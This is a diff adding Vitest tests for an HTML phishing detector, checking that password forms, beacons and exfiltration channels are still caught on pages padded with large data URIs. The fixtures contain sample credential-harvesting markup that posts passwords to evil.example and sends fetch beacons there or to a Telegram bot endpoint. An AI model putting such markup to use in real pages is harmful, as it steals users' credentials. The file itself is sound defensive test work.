@@ -2,6 +2,7 @@ import { describe, it, expect, vi } from "vitest";
 import {
   analyzeHtml,
   decodeObfuscatedLayers,
+  prepareHtmlScan,
   detectAndSanitizeHtml,
   detectDeterministicThreat,
   detectWithAi,
@@ -96,5 +97,59 @@ describe("obfuscated phishing detection", () => {
     for (let i = 0; i < 4; i++) html = wrapNestedObfuscation(html);
     const layers = decodeObfuscatedLayers(html);
     expect(layers.length).toBeLessThanOrEqual(6);
+  });
+});
+
+describe("large page fast path", () => {
+  // 压缩后的有效文本仍超过 64KB，确保真正走到切片路径（不只是折叠 data URI）
+  const filler = `<!-- ${"x".repeat(80 * 1024)} -->`;
+  const padding = `<img src="data:image/webp;base64,${"A".repeat(120 * 1024)}">${filler}`;
+
+  it("still detects credential signals hidden after a large inline data URI", () => {
+    const html = `<!doctype html><html><body>${padding}
+      <form action="https://evil.example/collect"><input type="password" name="pw"></form>
+      <script>fetch("https://evil.example/beacon")</script>
+    </body></html>`;
+    const { signals } = analyzeHtml(html);
+    expect(signals.passwordFields).toBe(1);
+    expect(signals.externalFormActions).toContain("https://evil.example/collect");
+    expect(signals.exfilChannels).toContain("external-fetch");
+    expect(detectDeterministicThreat(html).blocked).toBe(true);
+    expect(extractDomains(html)).toContain("evil.example");
+  });
+
+  it("extracts domains from JS href assignments on large pages", () => {
+    const html = `<!doctype html><html><body>${padding}<script>location.href="https://js-domain.example/x"</script></body></html>`;
+    expect(extractDomains(html)).toContain("js-domain.example");
+  });
+
+  it("counts tags embedded in script strings on large pages", () => {
+    const html = `<html><body>${padding}<script>document.write('<input type="password">');</script></body></html>`;
+    expect(analyzeHtml(html).signals.passwordFields).toBe(1);
+  });
+
+  it("reuses a prepared scan context consistently across all checks", async () => {
+    const html = `<!doctype html><html><body>${padding}<h1>普通页面</h1></body></html>`;
+    const ctx = prepareHtmlScan(html);
+    expect(detectAndSanitizeHtml(html, ctx).safe).toBe(true);
+    const first = analyzeHtml(html, ctx);
+    expect(analyzeHtml(html, ctx)).toBe(first);
+    expect(detectDeterministicThreat(html, ctx).blocked).toBe(false);
+    expect(extractDomains(html, ctx)).toEqual([]);
+    const run = vi.fn(async () => ({ response: '{"verdict":"safe","confidence":99,"reason":"ok"}' }));
+    const result = await detectWithAi({ run } as never, html, ctx);
+    expect(result.safe).toBe(true);
+    expect(run).toHaveBeenCalledTimes(1);
+  });
+
+  it("does not let the emailjs pattern swallow other exfil channels", () => {
+    const html = `<script>
+      const a = "service_abcdef";
+      fetch("https://api.telegram.org/bot123:ABC/sendMessage");
+      const b = "template_abcdef";
+    </script>`;
+    const { signals } = analyzeHtml(html);
+    expect(signals.exfilChannels).toContain("emailjs");
+    expect(signals.exfilChannels).toContain("telegram");
   });
 });
